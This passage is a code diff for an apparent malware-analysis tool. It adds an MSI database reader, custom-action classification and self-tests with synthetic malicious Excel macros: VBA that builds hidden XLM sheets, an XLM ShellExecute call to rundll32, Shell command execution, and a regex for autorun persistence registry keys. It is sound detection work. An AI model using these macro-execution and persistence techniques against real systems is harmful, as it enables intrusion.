+def _doc_is_msi(ole: Any, streams: list[str] | None = None) -> bool:
+    """Windows Installer database: MSI/MSP/MST root CLSID or the encoded '!_StringPool' table."""
+    with contextlib.suppress(Exception):
+        if (ole.root.clsid or "").upper() in _DOC_MSI_CLSIDS:
+            return True
+    names = streams if streams is not None else ["/".join(e) for e in ole.listdir()]
+    # U+4840 is the MSI table-name prefix ('!'); no other OLE format uses that code point.
+    return sum(1 for n in names if n.startswith("\u4840")) >= 2
+
+
 _DOC_OLE_FIELD_RE = re.compile(r"\x13\s*((?:HYPERLINK|INCLUDEPICTURE|INCLUDETEXT|DDEAUTO|DDE|QUOTE)\b[^\x13\x14\x15]{0,2000})", re.I)
 
 
@@ -21939,6 +24464,17 @@ def _doc_ole_analyze(ctx: AnalysisContext, layer: Layer, data: bytes) -> list[Ch
             msg = service("documents_msg_extract")
             ole.close()
             return list(msg(ctx, layer) or []) if msg else []
+        if _doc_is_msi(ole, streams):
+            msi = service("documents_msi_extract")
+            kids = None
+            if msi is not None:
+                _doc_ole_metadata(ctx, ole)
+                ole.close()
+                kids = msi(ctx, layer)
+            if kids is not None:
+                layer.notes.append("Windows Installer database (MSI)")
+                return list(kids)[: LIMITS["max_children_per_layer"]]
+            ole = olefile_mod.OleFileIO(data)
         enc = _doc_handle_encryption(ctx, layer, data)
         if enc is not None:
             return enc
@@ -22397,9 +24933,15 @@ def _doc_detect(data: bytes, filename: str) -> dict | None:
             with contextlib.suppress(Exception):
                 ole = olefile_mod.OleFileIO(data)
                 low = {"/".join(e).lower() for e in ole.listdir()}
+                clsid = (ole.root.clsid or "").upper() if ole.root is not None else ""
+                is_msi = _doc_is_msi(ole)
                 ole.close()
                 if any(s.startswith("__substg1.0_") for s in low):
                     return None          # Outlook MSG - containers detector claims it
+                if is_msi:
+                    sub = {"000C1086-0000-0000-C000-000000000046": "patch (.msp)",
+                           "000C1082-0000-0000-C000-000000000046": "transform (.mst)"}.get(clsid, "package (.msi)")
+                    return {"kind": "ole", "lang": None, "confidence": 0.97, "detail": f"Windows Installer {sub}"}
                 if "encryptioninfo" in low and "encryptedpackage" in low:
                     detail = "encrypted OOXML (ECMA-376) document"
                 elif "worddocument" in low:
@@ -22507,7 +25049,11 @@ def _doc_rule_links(ctx: AnalysisContext) -> None:
         if e.get("layer_id") is None and e.get("sha256") in by_hash:
             e["layer_id"] = by_hash[e["sha256"]]
     has_auto = any(m.get("triggers") for m in macros)
-    if has_auto and any(k[0] == "url" for k in ctx.iocs):
+    macro_labels = {lyr.label() for lyr in ctx.layers
+                    if lyr.kind == "script" and lyr.lang != "text" and lyr.parent is not None}
+    macro_urls = [i for (t, _), i in ctx.iocs.items() if t == "url" and any(
+        src in macro_labels or src.startswith(("VBA ", "XLM")) for src in i.sources)]
+    if has_auto and macro_urls:
         ctx.add_finding("autoexec_download", "Auto-exec macro with network indicators", "high", 35,
                         "An auto-executing macro chain leads to URLs (download / C2).",
                         ["T1204.002", "T1105", "T1059.005"], "macros", "behaviour")
@@ -23055,6 +25601,115 @@ def _st_doc_onenote_eq() -> None:
     assert "doc_equation_exploit" in ctx2.findings and "T1203" in ctx2.findings["doc_equation_exploit"].attack
 
 
+def _doc_test_xlsm_vba(vba_code: str, module: str, sheet_xml: str, shared: list[str] | None = None,
+                       sheet_rels: str = "", drawing: str = "") -> bytes:
+    """Synthetic xlsm: one worksheet (+ optional sharedStrings / hyperlinks / drawing) and a VBA module."""
+    ns = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
+    ct = ('<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">'
+          '<Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>'
+          '<Default Extension="xml" ContentType="application/xml"/>'
+          '<Default Extension="bin" ContentType="application/vnd.ms-office.vbaProject"/>'
+          '<Override PartName="/xl/workbook.xml" ContentType="application/vnd.ms-excel.sheet.macroEnabled.main+xml"/>'
+          '<Override PartName="/xl/worksheets/sheet1.xml" ContentType="application/vnd.openxmlformats-officedocument.spreadsheetml.worksheet+xml"/>'
+          '</Types>')
+    rels = (f'<?xml version="1.0"?><Relationships xmlns="{_DOC_TEST_PR}"><Relationship Id="rId1" '
+            'Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="xl/workbook.xml"/></Relationships>')
+    wb = (f'<?xml version="1.0" encoding="UTF-8"?><workbook xmlns="{ns}" xmlns:r="{_DOC_TEST_R}"><sheets>'
+          '<sheet name="Data" sheetId="1" r:id="rId1"/></sheets></workbook>')
+    wrels = (f'<?xml version="1.0"?><Relationships xmlns="{_DOC_TEST_PR}">'
+             '<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/worksheet" Target="worksheets/sheet1.xml"/>'
+             '<Relationship Id="rId2" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/sharedStrings" Target="sharedStrings.xml"/>'
+             '<Relationship Id="rId9" Type="http://schemas.microsoft.com/office/2006/relationships/vbaProject" Target="vbaProject.bin"/>'
+             '</Relationships>')
+    parts: dict[str, bytes | str] = {
+        "[Content_Types].xml": ct, "_rels/.rels": rels, "xl/workbook.xml": wb, "xl/_rels/workbook.xml.rels": wrels,
+        "xl/worksheets/sheet1.xml": f'<?xml version="1.0" encoding="UTF-8"?><worksheet xmlns="{ns}" '
+                                    f'xmlns:r="{_DOC_TEST_R}">{sheet_xml}</worksheet>',
+        "xl/vbaProject.bin": _doc_test_vba_project(vba_code, module)}
+    if shared is not None:
+        parts["xl/sharedStrings.xml"] = (f'<?xml version="1.0" encoding="UTF-8"?><sst xmlns="{ns}">' + "".join(
+            f"<si><t>{html.escape(x, quote=False)}</t></si>" for x in shared) + "</sst>")
+    if sheet_rels:
+        parts["xl/worksheets/_rels/sheet1.xml.rels"] = (f'<?xml version="1.0"?><Relationships xmlns="{_DOC_TEST_PR}">'
+                                                         + sheet_rels + "</Relationships>")
+    if drawing:
+        parts["xl/drawings/drawing1.xml"] = drawing
+    return _doc_test_zip(parts)
+
+
+@selftest("documents: localized (Italian/German/French) XLM formulas mapped to English", "documents")
+def _st_doc_xlm_delocalize() -> None:
+    e, n = xlm_delocalize('=RICHIAMA("a;b";"c";1,5;{"x"\\"y";"z"\\"w"};VERO)')
+    assert e == '=CALL("a;b","c",1.5,{"x","y";"z","w"},TRUE)' and n == 2, e
+    assert xlm_delocalize('=SE(VAL.NUMERO(RICERCA("w";INFO.AREA.DI.LAVORO(1)));;CHIUDI(FALSO))')[0] == \
+        '=IF(ISNUMBER(SEARCH("w",GET.WORKSPACE(1))),,CLOSE(FALSE))'
+    assert xlm_delocalize('=NOME.RIF("p";STRINGA.ESTRAI("hello";2;3))')[0] == '=SET.NAME("p",MID("hello",2,3))'
+    assert xlm_delocalize('=AUFRUFEN("x";"y")')[0] == '=CALL("x","y")'
+    assert xlm_delocalize('=APPELER("x";GAUCHE("ab";1))')[0] == '=CALL("x",LEFT("ab",1))'
+    assert xlm_delocalize('=CALL("Kernel32","Sleep","JJ",SE)') == ('=CALL("Kernel32","Sleep","JJ",SE)', 0)
+    arr = _doc_xlm_inline_arrays(['=SET.NAME("T",{"he","llo"})', '=ALERT(INDEX(T,1)&INDEX(T,2))'])
+    assert arr == ['=SET.NAME("T","he")', '=ALERT("he"&"llo")'], arr
+    ctx = AnalysisContext(b"x", "x")
+    try:
+        keys = _doc_xlm_behaviour(ctx, 'CALL("Shell32","ShellExecuteA","JJCCCCJ",0,"Open","rundll32",0,0)', "XLM test")
+        assert "xlm_shellexecute" in keys and "xlm_lolbin" in keys and "xlm_exec" in keys, keys
+    finally:
+        ctx.cleanup()
+
+
+@selftest("documents: VBA builds a hidden XLM sheet from cell constants (rebuilt + emulated)", "documents")
+def _st_doc_vba_builds_xlm() -> None:
+    vba = ('Function Dec(e As String, g As Integer)\n    h = Right(e, Len(e) - g)\n    Dec = Left(h, Len(h) - g)\n'
+           'End Function\nFunction Build() As Variant\nK = 2\n'
+           'For Each c In Sheets(K).UsedRange.SpecialCells(xlCellTypeConstants)\nB = B & Dec("" & c, c.Column)\nNext\n'
+           'Build = Split(B, "|")\nEnd Function\nSub Go()\n'
+           'Excel4MacroSheets.Add Before:=Worksheets(1): ActiveSheet.Visible = xlSheetHidden\n'
+           'For Each f In Build\nSheets(1).[A1].FormulaLocal = "=" & f\nRun "A1"\nNext\nEnd Sub\n')
+    shared = ['#AVVISO("hel#', '##lo";1)|RIT##', '#ORNO()#']
+    sheet = ('<sheetData><row r="1"><c r="A1" t="s"><v>0</v></c><c r="B1" t="s"><v>1</v></c></row>'
+             '<row r="2"><c r="A2" t="s"><v>2</v></c><c r="C2"><f>1+1</f><v>2</v></c></row></sheetData><drawing r:id="rId1"/>')
+    drawing = ('<xdr:wsDr xmlns:xdr="http://schemas.openxmlformats.org/drawingml/2006/spreadsheetDrawing">'
+               '<xdr:twoCellAnchor><xdr:pic macro="[0]!Module1.Go"/></xdr:twoCellAnchor></xdr:wsDr>')
+    data = _doc_test_xlsm_vba(vba, "Module1", sheet, shared, drawing=drawing)
+    ctx, kids = _doc_test_run(data, "ooxml", "builder.xlsm")
+    assert "vba_builds_xlm" in ctx.findings and ctx.findings["vba_builds_xlm"].severity == "high", list(ctx.findings)
+    assert "doc_shape_macro" in ctx.findings and ctx.findings["doc_shape_macro"].severity == "medium"
+    xl = [k for k in kids if k.lang == "xlm"]
+    if service("vbs_emulate") is None:
+        assert any(k.lang == "text" for k in kids), "no cell-constant fallback layer"
+        return
+    assert xl, f"no rebuilt XLM layer; notes={ctx.layers[0].notes}"
+    text = xl[0].data.decode()
+    assert '=AVVISO("hello";1)' in text and '=ALERT("hello",1)' in text and "=RETURN()" in text, text[:600]
+    assert "vba_xlm_rebuilt" in ctx.findings
+    assert not any(k in ctx.findings for k in ("xlm_download", "xlm_shellexecute", "xlm_lolbin"))
+
+
+@selftest("documents: Worksheet_Change + cell hyperlinks is not an auto-exec downloader", "documents")
+def _st_doc_event_handler_benign() -> None:
+    vba = ('Private Sub Worksheet_Change(ByVal Target As Range)\n    Call Recalc\n'
+           '    Application.Run "SaveData"\n    Range("A1").Value = 1\nEnd Sub\n'
+           'Sub Recalc()\n    Dim Shell As Object\n    Range("B1").Value = Now\nEnd Sub\n')
+    sheet = ('<sheetData><row r="1"><c r="A1" t="s"><v>0</v></c></row></sheetData>'
+             '<hyperlinks><hyperlink ref="A1" r:id="rId1"/></hyperlinks>')
+    rels = ('<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" '
+            'Target="https://campaign.example.test/page" TargetMode="External"/>')
+    data = _doc_test_xlsm_vba(vba, "Sheet1", sheet, ["https://campaign.example.test/page"], sheet_rels=rels)
+    ctx, _kids = _doc_test_run(data, "ooxml", "tracker.xlsm")
+    bad = {"vba_autoexec", "vba_autoexec_exec", "autoexec_download", "vba_event_exec"} & set(ctx.findings)
+    assert not bad, bad
+    assert "vba_event_handler" in ctx.findings and ctx.findings["vba_event_handler"].severity == "info"
+    assert not [f for f in ctx.findings.values() if f.severity in ("high", "critical")], list(ctx.findings)
+    assert any(k[0] == "url" for k in ctx.iocs)          # the hyperlink is still reported as a fact
+    assert _doc_vba_exec_evidence('Sub A()\n  Call Foo\n  Application.Run "Bar"\n  x = "Shell32"\nEnd Sub') == []
+    assert _doc_vba_exec_evidence('Sub A()\n  CreateObject("WScript.Shell").Run "cmd /c echo hello"\nEnd Sub')
+    assert _doc_vba_exec_evidence('Sub A()\n  r = Shell("calc.exe", 1)\nEnd Sub')
+    # same handler with a real execution call is flagged (event-triggered, not on-open)
+    vba2 = 'Private Sub Worksheet_Change(ByVal Target As Range)\n    Shell "cmd /c echo hello", 0\nEnd Sub\n'
+    ctx2, _ = _doc_test_run(_doc_test_xlsm_vba(vba2, "Sheet1", sheet, ["x"], sheet_rels=rels), "ooxml", "t2.xlsm")
+    assert "vba_event_exec" in ctx2.findings and "vba_autoexec" not in ctx2.findings, list(ctx2.findings)
+
+
 # ----- part: 71_containers.py --------------------------------------------
 # =============================================================================
 # DOCUMENTS  (containers: LNK, EML, MSG, ISO/IMG, ZIP, 7z, RAR, GZip)
@@ -23063,6 +25718,7 @@ def _st_doc_onenote_eq() -> None:
 # (members, total bytes, compression ratio, nesting) are enforced and limit
 # hits are recorded as layer notes.  Nothing here runs sample content.
 
+import codecs
 import email
 import email.policy
 import email.utils
@@ -24360,6 +27016,722 @@ def _st_ctr_java() -> None:
         ctx.add_layer(kids[0].data, parent=root, child=kids[0])
         _ctr_rule_java(ctx)
         assert "java_exec" in ctx.findings, list(ctx.findings)
+    finally:
+        ctx.cleanup()
+
+
+# --- Windows Installer (MSI / MSP / MST) ------------------------------------------------
+# Pure-python reader on top of olefile (MS-CFB).  Stream names are compressed
+# into the CJK range (0x3800-0x47FF: two base-64 characters, 0x4800-0x483F: one,
+# 0x4840: table prefix '!').  Tables are column-major; _StringPool/_StringData
+# hold every string (3-byte string refs when the pool header's bit 31 is set);
+# int16 cells are stored +0x8000 and int32 cells +0x80000000 (0 = NULL).
+# Sources: Wine dlls/msi (table.c, string.c), MS docs "Custom Action Types".
+
+_MSI_B64 = "0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz._"
+_MSI_CLSIDS = {"000C1084-0000-0000-C000-000000000046": "Windows Installer package (.msi)",
+               "000C1086-0000-0000-C000-000000000046": "Windows Installer patch (.msp)",
+               "000C1082-0000-0000-C000-000000000046": "Windows Installer transform (.mst)"}
+_MSI_MAX_ROWS = 20000
+_MSI_CA_BASE = {
+    1: ("DLL stored in the Binary table", "exec_binary"), 2: ("EXE stored in the Binary table", "exec_binary"),
+    5: ("JScript stored in the Binary table", "script_binary"),
+    6: ("VBScript stored in the Binary table", "script_binary"),
+    7: ("Nested installation from a sub-storage", "nested"),
+    17: ("DLL installed with the product (File table)", "exec_file"),
+    18: ("EXE installed with the product (File table)", "exec_file"),
+    19: ("Display an error message and abort", "error"),
+    21: ("JScript file installed with the product", "script_file"),
+    22: ("VBScript file installed with the product", "script_file"),
+    23: ("Nested installation from the source tree", "nested"),
+    34: ("EXE run from a directory (Target = command line)", "exec_cmd"),
+    35: ("Set a directory to formatted text", "set"),
+    37: ("Inline JScript (Target)", "script_inline"), 38: ("Inline VBScript (Target)", "script_inline"),
+    39: ("Nested installation of an advertised product", "nested"),
+    50: ("EXE named by a property (Target = arguments)", "exec_cmd"),
+    51: ("Set a property to formatted text", "set"),
+    53: ("JScript stored in a property", "script_property"),
+    54: ("VBScript stored in a property", "script_property"),
+}
+_MSI_SEQ_TABLES = ("InstallExecuteSequence", "InstallUISequence", "AdminExecuteSequence",
+                   "AdminUISequence", "AdvtExecuteSequence")
+_MSI_RUN_KEY_RE = re.compile(r"(?i)\\(?:Run|RunOnce|RunServices|RunOnceEx)\\?$|Winlogon|Image File Execution Options|"
+                             r"Explorer\\Shell Folders|Policies\\Explorer\\Run")
+
+
+def msi_decode_name(name: str) -> str:
+    """Decode an MSI-compressed OLE stream name ('!' prefix marks a table)."""
+    out = []
+    for ch in name:
+        c = ord(ch)
+        if 0x3800 <= c < 0x4800:
+            c -= 0x3800
+            out.append(_MSI_B64[c & 0x3F] + _MSI_B64[(c >> 6) & 0x3F])
+        elif 0x4800 <= c < 0x4840:
+            out.append(_MSI_B64[c - 0x4800])
+        elif c == 0x4840:
+            out.append("!")
+        else:
+            out.append(ch)
+    return "".join(out)
+
+
+def msi_ca_type(t: int | None) -> dict:
+    """Decode a CustomAction Type: {base, desc, category, flags[]}."""
+    t = int(t or 0)
+    base = t & 0x3F
+    desc, cat = _MSI_CA_BASE.get(base, (f"custom action base type {base}", "other"))
+    flags = []
+    if t & 0x40:
+        flags.append("continue on error")
+    if t & 0x80:
+        flags.append("asynchronous")
+    if t & 0x400:
+        flags.append("deferred (in-script)")
+        if t & 0x100:
+            flags.append("rollback")
+        if t & 0x200:
+            flags.append("commit")
+        if t & 0x800:
+            flags.append("no impersonation (runs as SYSTEM)")
+    else:
+        sched = t & 0x300
+        if sched:
+            flags.append({0x100: "first sequence", 0x200: "once per process", 0x300: "client repeat"}[sched])
+    if t & 0x1000:
+        flags.append("terminal-server aware")
+    if t & 0x2000:
+        flags.append("patch uninstall")
+    if t & 0x4000:
+        flags.append("hidden target (not logged)")
+    return {"base": base, "desc": desc, "category": cat, "flags": flags}
+
+
+class _MsiDb:
+    """Read-only MSI database view on an open olefile.OleFileIO."""
+
+    def __init__(self, ole: Any) -> None:
+        self.ole = ole
+        self.streams: dict[str, list[str]] = {}
+        for e in ole.listdir(streams=True, storages=False):
+            self.streams["/".join(msi_decode_name(x) for x in e)] = e
+        self.notes: list[str] = []
+        self.strings, self.sref = self._string_pool()
+        self.columns = self._columns()
+
+    def read(self, name: str, limit: int | None = None) -> bytes:
+        e = self.streams.get(name)
+        if e is None:
+            return b""
+        try:
+            with self.ole.openstream(e) as fh:
+                return fh.read(limit if limit is not None else LIMITS["max_layer_bytes"])
+        except Exception:  # noqa: BLE001 - corrupt sector chains
+            return b""
+
+    def size(self, name: str) -> int:
+        e = self.streams.get(name)
+        try:
+            return int(self.ole.get_size(e)) if e is not None else 0
+        except Exception:  # noqa: BLE001
+            return 0
+
+    def _string_pool(self) -> tuple[list[str | None], int]:
+        pool, blob = self.read("!_StringPool"), self.read("!_StringData")
+        if len(pool) < 4:
+            return [None], 2
+        head = struct.unpack_from("<I", pool, 0)[0]
+        sref = 3 if head & 0x80000000 else 2
+        cp = head & 0xFFFF
+        enc = "utf-8" if cp == 65001 else (f"cp{cp}" if cp else "cp1252")
+        try:
+            codecs.lookup(enc)
+        except LookupError:
+            enc = "cp1252"
+        strings: list[str | None] = [None]
+        n, i, off = len(pool) // 4, 1, 0
+        while i < n and len(strings) < 2_000_000:
+            ln, refs = struct.unpack_from("<HH", pool, i * 4)
+            if ln == 0 and refs == 0:
+                strings.append("")
+                i += 1
+                continue
+            if ln == 0:
+                if i + 1 >= n:
+                    break
+                lo, hi = struct.unpack_from("<HH", pool, (i + 1) * 4)
+                ln = (hi << 16) | lo
+                i += 2
+            else:
+                i += 1
+            strings.append(blob[off:off + ln].decode(enc, "replace"))
+            off += ln
+        if off > len(blob):
+            self.notes.append("MSI string pool longer than _StringData (truncated database)")
+        return strings, sref
+
+    def s(self, ref: int) -> str | None:
+        return self.strings[ref] if 0 < ref < len(self.strings) else None
+
+    @staticmethod
+    def _width(ctype: int, sref: int) -> int:
+        if (ctype & ~0x1000) == 0x0900:      # binary (stream) column
+            return 2
+        if ctype & 0x0800:
+            return sref
+        return 2 if (ctype & 0xFF) <= 2 else 4
+
+    def _raw_rows(self, data: bytes, types: list[int]) -> list[list[int]]:
+        widths = [self._width(t, self.sref) for t in types]
+        rsize = sum(widths)
+        if not rsize:
+            return []
+        nrows = min(len(data) // rsize, _MSI_MAX_ROWS)
+        total = len(data) // rsize
+        rows = [[0] * len(types) for _ in range(nrows)]
+        base = 0
+        for j, w in enumerate(widths):
+            for r in range(nrows):
+                o = base + r * w
+                rows[r][j] = int.from_bytes(data[o:o + w], "little")
+            base += w * total
+        return rows
+
+    def _columns(self) -> dict[str, list[tuple[str, int]]]:
+        data = self.read("!_Columns")
+        cols: dict[str, list[tuple[int, str, int]]] = {}
+        for tab, num, name, typ in self._raw_rows(data, [0x0D48, 0x0502, 0x0D48, 0x0502]):
+            tname, cname = self.s(tab), self.s(name)
+            if not tname or not cname or not num:
+                continue
+            cols.setdefault(tname, []).append((num - 0x8000, cname, (typ - 0x8000) & 0xFFFF if typ else 0))
+        out: dict[str, list[tuple[str, int]]] = {}
+        for t, lst in cols.items():
+            out[t] = [(n, ty) for _, n, ty in sorted(lst)]
+        for e in self.streams:
+            if e.startswith("!") and e[1:] not in out and not e.startswith("!_"):
+                self.notes.append(f"table stream {e[1:]} has no _Columns definition")
+        return out
+
+    def tables(self) -> list[str]:
+        data = self.read("!_Tables")
+        names = [self.s(r[0]) for r in self._raw_rows(data, [0x0D48])]
+        return [n for n in names if n] or sorted(self.columns)
+
+    def table(self, name: str) -> list[dict]:
+        cols = self.columns.get(name)
+        if not cols:
+            return []
+        types = [t for _, t in cols]
+        out = []
+        for raw in self._raw_rows(self.read("!" + name), types):
+            row: dict[str, Any] = {}
+            for (cname, ctype), v in zip(cols, raw, strict=True):
+                if (ctype & ~0x1000) == 0x0900:
+                    row[cname] = "[stream]"
+                elif ctype & 0x0800:
+                    row[cname] = self.s(v)
+                elif (ctype & 0xFF) <= 2:
+                    row[cname] = (v - 0x8000) if v else None
+                else:
+                    row[cname] = (v - 0x80000000) if v else None
+            out.append(row)
+        return out
+
+
+def _msi_random_value(v: str) -> bool:
+    """Heuristic: long single-token mixed-case alphanumerics with no vowel structure."""
+    if not v or len(v) < 10 or not re.fullmatch(r"[A-Za-z0-9]{10,200}", v):
+        return False
+    if v.isdigit() or v.isupper() and len(v) == 32 or re.fullmatch(r"[0-9A-Fa-f]{16,}", v):
+        return False
+    changes = sum(1 for a, b in zip(v, v[1:]) if a.isupper() != b.isupper() and a.isalpha() and b.isalpha())
+    vowels = sum(1 for c in v.lower() if c in "aeiouy")
+    return changes >= len(v) * 0.3 or vowels < len(v) * 0.15
+
+
+def _msi_parse_ole(ole: Any) -> dict | None:
+    """Parse an open OLE file as an MSI database (keeps ``_reader`` for stream access)."""
+    clsid = (ole.root.clsid or "").upper() if ole.root is not None else ""
+    try:
+        db = _MsiDb(ole)
+    except Exception as exc:  # noqa: BLE001 - malformed database
+        if clsid not in _MSI_CLSIDS:
+            return None
+        return {"clsid": clsid, "kind": _MSI_CLSIDS[clsid], "error": f"{type(exc).__name__}: {exc}"[:300],
+                "tables": [], "custom_actions": [], "sequences": {}, "properties": {}, "files": [],
+                "media": [], "binaries": [], "registry": [], "streams": [], "notes": [], "_reader": None}
+    if clsid not in _MSI_CLSIDS and "!_StringPool" not in db.streams and "!_Tables" not in db.streams:
+        return None
+    tables = db.tables()
+    props = {r.get("Property") or "": r.get("Value") or "" for r in db.table("Property") if r.get("Property")}
+    seqs: dict[str, dict[str, dict]] = {}
+    for st in _MSI_SEQ_TABLES:
+        for r in db.table(st):
+            if r.get("Action"):
+                seqs.setdefault(r["Action"], {})[st] = {"sequence": r.get("Sequence"),
+                                                       "condition": r.get("Condition") or ""}
+    cas = []
+    for r in db.table("CustomAction")[:2000]:
+        t = r.get("Type") or 0
+        info = msi_ca_type(t)
+        act = r.get("Action") or ""
+        where = seqs.get(act, {})
+        seq = where.get("InstallExecuteSequence") or where.get("InstallUISequence") or \
+            next(iter(where.values()), {})
+        cas.append({"action": act, "type": t, "type_desc": info["desc"] + (
+                    " [" + ", ".join(info["flags"]) + "]" if info["flags"] else ""),
+                    "category": info["category"], "flags": info["flags"],
+                    "source": r.get("Source") or "", "target": r.get("Target") or "",
+                    "sequence": seq.get("sequence"), "condition": seq.get("condition", ""),
+                    "sequence_tables": sorted(where)})
+    files = [{"file": r.get("File"), "component": r.get("Component_"), "name": r.get("FileName"),
+              "size": r.get("FileSize"), "version": r.get("Version"), "sequence": r.get("Sequence")}
+             for r in db.table("File")[:2000]]
+    media = [{"disk_id": r.get("DiskId"), "last_sequence": r.get("LastSequence"),
+              "cabinet": r.get("Cabinet") or ""} for r in db.table("Media")]
+    binaries = []
+    for r in db.table("Binary")[:500]:
+        nm = r.get("Name") or ""
+        sname = f"Binary.{nm}"
+        binaries.append({"name": nm, "stream": sname, "size": db.size(sname)})
+    registry = [{"root": r.get("Root"), "key": r.get("Key") or "", "name": r.get("Name") or "",
+                 "value": r.get("Value") or ""} for r in db.table("Registry")[:2000]]
+    return {"clsid": clsid, "kind": _MSI_CLSIDS.get(clsid, "Windows Installer database"),
+            "tables": tables, "custom_actions": cas, "sequences": seqs, "properties": props,
+            "files": files, "media": media, "binaries": binaries, "registry": registry,
+            "streams": [(s, db.size(s)) for s in sorted(db.streams)[:5000]], "notes": db.notes,
+            "_reader": db}
+
+
+def msi_parse(data: bytes) -> dict | None:
+    """Parse an MSI database: {"clsid","kind","tables","custom_actions","sequences","properties",
+    "files","media","binaries","registry","streams","notes"} or None when it is not an MSI."""
+    olefile_mod = optional_import("olefile")
+    if olefile_mod is None:
+        return None
+    try:
+        ole = olefile_mod.OleFileIO(data)
+    except Exception:  # noqa: BLE001
+        return None
+    try:
+        info = _msi_parse_ole(ole)
+        if info is not None:
+            info.pop("_reader", None)
+        return info
+    finally:
+        with contextlib.suppress(Exception):
+            ole.close()
+
+
+_MSI_CA_SEVERITY = {"exec_binary": 40, "script_binary": 40, "script_inline": 40, "script_property": 35,
+                    "exec_cmd": 35, "exec_file": 15, "script_file": 25}
+
+
+@provide("documents_msi_extract")
+def documents_msi_extract(ctx: AnalysisContext, layer: Layer) -> list[Child] | None:
+    """MSI/MSP/MST: tables -> ctx.document['msi'], findings and Children (Binary streams,
+    script custom actions, command lines, embedded cabinets).  None when not an MSI."""
+    olefile_mod = optional_import("olefile")
+    if olefile_mod is None:
+        return None
+    try:
+        ole = olefile_mod.OleFileIO(layer.data)
+    except Exception:  # noqa: BLE001
+        return None
+    try:
+        info = _msi_parse_ole(ole)
+        if info is None:
+            return None
+        return _msi_extract(ctx, layer, info)
+    finally:
+        with contextlib.suppress(Exception):
+            ole.close()
+
+
+def _msi_extract(ctx: AnalysisContext, layer: Layer, info: dict) -> list[Child]:
+    db: _MsiDb | None = info.pop("_reader", None)
+    src = layer.label()
+    md = ctx.document.setdefault("metadata", {})
+    md["format"] = info["kind"]
+    if info.get("error"):
+        layer.notes.append(f"MSI database not parsed: {info['error']}")
+    layer.notes.append(f"{info['kind']}: {len(info['tables'])} tables, {len(info['custom_actions'])} custom "
+                       f"action(s), {len(info['files'])} file(s), {len(info['binaries'])} Binary stream(s)")
+    layer.notes.extend(info.get("notes", [])[:10])
+    for name, size in info.get("streams", []):
+        note = "table" if name.startswith("!") else ("Binary table stream" if name.startswith("Binary.") else "")
+        _ctr_struct(ctx, name, "msi_table" if name.startswith("!") else "stream", size, note)
+    bins_used = {c["source"]: c for c in info["custom_actions"] if c["category"] in ("exec_binary", "script_binary")}
+    ctx.document["msi"] = {
+        "custom_actions": [{k: c[k] for k in ("action", "type", "type_desc", "source", "target", "sequence",
+                                                "condition", "category")} for c in info["custom_actions"]],
+        "properties": dict(list(info["properties"].items())[:500]),
+        "files": info["files"][:500], "binaries": info["binaries"], "media": info["media"],
+        "tables": info["tables"], "registry": info["registry"][:200]}
+    children: list[Child] = []
+    budget = _CtrBudget(ctx, layer)
+    nest = _ctr_nesting(ctx, layer) + 1
+    # Binary streams (custom action DLL/EXE/scripts, UI bitmaps, WiX helper DLLs).
+    for b in info["binaries"]:
+        if db is None or not budget.admit(b["stream"], b["size"]):
+            continue
+        blob = db.read(b["stream"])
+        if not blob:
+            continue
+        ca = bins_used.get(b["name"])
+        lang = None
+        kind = None
+        if ca and ca["type"] & 0x3F in (5, 6):
+            lang, kind = ("jscript" if ca["type"] & 0x3F == 5 else "vbscript"), "script"
+        pe = blob[:2] == b"MZ" and b"PE\x00\x00" in blob[:4096]
+        b["sha256"] = sha256_hex(blob)
+        b["pe"] = pe
+        b["used_by"] = ca["action"] if ca else None
+        ctx.document.setdefault("embedded", []).append({
+            "name": b["stream"], "type": "pe" if pe else (_doc_magic_type(blob, b["name"]) if "_doc_magic_type" in globals() else ""),
+            "size": len(blob), "sha256": b["sha256"], "source": f"MSI Binary table ({src})", "layer_id": None})
+        children.append(Child(data=blob, technique="MSI Binary table stream extraction", engine="msi",
+                              kind=kind, lang=lang, name=b["stream"], is_payload=pe,
+                              source=f"MSI Binary stream {b['name']}" + (f" (custom action {ca['action']})" if ca else ""),
+                              meta={"container_nesting": nest, "msi_custom_action": ca["action"] if ca else None}))
+    # Embedded cabinets ('#name' in the Media table).
+    for m in info["media"]:
+        cab = m.get("cabinet") or ""
+        if not cab.startswith("#") or db is None:
+            continue
+        sname = cab[1:]
+        if not budget.admit(sname, db.size(sname)):
+            continue
+        blob = db.read(sname)
+        if blob:
+            ctx.document.setdefault("embedded", []).append({
+                "name": sname, "type": "cab" if blob[:4] == b"MSCF" else "", "size": len(blob),
+                "sha256": sha256_hex(blob), "source": f"MSI Media table ({src})", "layer_id": None})
+            children.append(Child(data=blob, technique="MSI embedded cabinet extraction", engine="msi",
+                                  name=sname, source=f"MSI embedded cabinet {sname}",
+                                  meta={"container_nesting": nest}))
+    # Script / command-line custom actions.
+    for c in info["custom_actions"]:
+        base = c["type"] & 0x3F
+        text = ""
+        if base in (37, 38):
+            text = c["target"]
+        elif base in (53, 54):
+            text = info["properties"].get(c["source"], "")
+        if text and budget.admit(c["action"], len(text)):
+            children.append(Child(data=text.encode("utf-8", "replace"), technique="MSI custom action script",
+                                  engine="msi", kind="script", lang="jscript" if base in (37, 53) else "vbscript",
+                                  name=f"CustomAction {c['action']}", source=f"MSI custom action {c['action']}",
+                                  meta={"container_nesting": nest}))
+        if base in (34, 50) and c["target"]:
+            exe = c["source"] if base == 34 else info["properties"].get(c["source"], c["source"])
+            cmd = c["target"] if base == 34 else f"{exe} {c['target']}".strip()
+            c["command"] = cmd
+            if budget.admit(c["action"], len(cmd)):
+                children.append(Child(data=cmd.encode("utf-8", "replace"), technique="MSI custom action command line",
+                                      engine="msi", kind="script",
+                                      lang="powershell" if re.search(r"(?i)\b(powershell|pwsh)\b", cmd) else "batch",
+                                      name=f"CustomAction {c['action']}", source=f"MSI custom action {c['action']}",
+                                      meta={"container_nesting": nest}))
+    for c in info["custom_actions"]:
+        for txt in (c["target"], c.get("command", "")):
+            for u in re.findall(r"(?i)\b(?:https?|ftp)://[^\s\"'<>]{3,500}", txt or ""):
